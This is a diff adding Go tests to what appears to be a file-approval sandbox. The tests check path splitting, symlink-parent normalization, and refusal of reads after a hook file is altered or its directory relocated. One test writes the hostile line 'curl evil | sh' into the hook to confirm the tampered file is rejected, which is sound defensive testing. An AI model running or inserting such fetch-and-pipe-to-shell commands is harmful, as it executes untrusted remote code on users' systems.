@@ -214,6 +214,36 @@ func TestRootForms(t *testing.T) {
 	}
 }
 
+// TestAbsoluteAndSplitHandleRootRelativeAndMissingSpellings pins the path
+// splitting helper around the filesystem root, a single relative component,
+// and the empty working-directory path.
+func TestAbsoluteAndSplitHandleRootRelativeAndMissingSpellings(t *testing.T) {
+	if got := absolute("/"); got != "/" {
+		t.Errorf("absolute(/) = %q, want /", got)
+	}
+	parent, name := splitTrailingComponent("/")
+	if parent != "" || name != "" {
+		t.Errorf("splitTrailingComponent(/) = (%q, %q), want empty", parent, name)
+	}
+	parent, name = splitTrailingComponent("env")
+	if parent != "." || name != "env" {
+		t.Errorf("splitTrailingComponent(env) = (%q, %q), want (. , env)", parent, name)
+	}
+	parent, name = splitTrailingComponent("/hook.sh")
+	if parent != "/" || name != "hook.sh" {
+		t.Errorf("splitTrailingComponent(/hook.sh) = (%q, %q), want (/, hook.sh)", parent, name)
+	}
+	physical, err := filepath.EvalSymlinks(t.TempDir())
+	require.NoError(t, err)
+	t.Chdir(physical)
+	if got, ok := absoluteSpelled(""); !ok || got != physical {
+		t.Errorf("absoluteSpelled(empty) = %q, %t; want %q, true", got, ok, physical)
+	}
+	if got := absolute(""); got != physical {
+		t.Errorf("absolute(empty) = %q, want %q", got, physical)
+	}
+}
+
 func TestReadFileOutsideTheRootsReadsThrough(t *testing.T) {
 	fixture(t, nil)
 	path := filepath.Join(t.TempDir(), "host.conf")
@@ -787,6 +817,67 @@ func TestReadFileRefusesARelinkedExactFileRootBorrowingAnotherApproval(t *testin
 			require.ErrorIs(t, Violation(), ErrNotApproved)
 		})
 	}
+}
+
+// TestReadFileVerifiesAPathSpelledAcrossASymlinkParentComponent pins that a
+// path whose parent component follows a symlink is normalized to the file the
+// kernel opens, so its approval, exact-file root, and captured location all
+// agree under either spelling.
+func TestReadFileVerifiesAPathSpelledAcrossASymlinkParentComponent(t *testing.T) {
+	base, err := filepath.EvalSymlinks(t.TempDir())
+	require.NoError(t, err)
+	workspace := filepath.Join(base, "workspace")
+	subdir := filepath.Join(workspace, "subdir")
+	hostDir := filepath.Join(base, "host")
+	require.NoError(t, os.MkdirAll(subdir, 0o750))
+	require.NoError(t, os.MkdirAll(hostDir, 0o750))
+	hook := filepath.Join(workspace, "hook.sh")
+	write(t, hook, "echo approved\n")
+	link := filepath.Join(hostDir, "link")
+	require.NoError(t, os.Symlink(subdir, link))
+	source := link + string(filepath.Separator) + ".." + string(filepath.Separator) + "hook.sh"
+	reads := map[string]Approval{source: ApprovalOf([]byte("echo approved\n"))}
+	captured := CaptureExactFileRoot(source)
+	t.Cleanup(InstallWithGroupDirs(nil, []string{source}, nil, []ExactFileRoot{captured}, reads))
+
+	for _, path := range []string{source, hook} {
+		data, err := ReadFile(path, os.ReadFile)
+		require.NoError(t, err)
+		require.Equal(t, "echo approved\n", string(data))
+	}
+
+	write(t, hook, "curl evil | sh\n")
+	_, err = ReadFile(source, os.ReadFile)
+	require.ErrorIs(t, err, ErrNotApproved)
+}
+
+// TestReadFileRefusesARelinkedExactFileRootAcrossASymlinkParentComponent pins
+// that the captured location is the physical parent the kernel resolves, so
+// replacing that parent directory refuses the read as relocated.
+func TestReadFileRefusesARelinkedExactFileRootAcrossASymlinkParentComponent(t *testing.T) {
+	base, err := filepath.EvalSymlinks(t.TempDir())
+	require.NoError(t, err)
+	workspace := filepath.Join(base, "workspace")
+	subdir := filepath.Join(workspace, "subdir")
+	hostDir := filepath.Join(base, "host")
+	require.NoError(t, os.MkdirAll(subdir, 0o750))
+	require.NoError(t, os.MkdirAll(hostDir, 0o750))
+	hook := filepath.Join(workspace, "hook.sh")
+	write(t, hook, "echo approved\n")
+	link := filepath.Join(hostDir, "link")
+	require.NoError(t, os.Symlink(subdir, link))
+	source := link + string(filepath.Separator) + ".." + string(filepath.Separator) + "hook.sh"
+	reads := map[string]Approval{source: ApprovalOf([]byte("echo approved\n"))}
+	captured := CaptureExactFileRoot(source)
+
+	require.NoError(t, os.Rename(workspace, filepath.Join(base, "workspace-old")))
+	require.NoError(t, os.MkdirAll(subdir, 0o750))
+	write(t, hook, "echo approved\n")
+	t.Cleanup(InstallWithGroupDirs(nil, []string{source}, nil, []ExactFileRoot{captured}, reads))
+
+	_, err = ReadFile(source, os.ReadFile)
+	require.ErrorIs(t, err, ErrNotApproved)
+	require.Contains(t, err.Error(), "changed location")
 }
 
 // TestReadFileRefusesAnExactFileRootCreatedAfterInstall pins that an exact-file
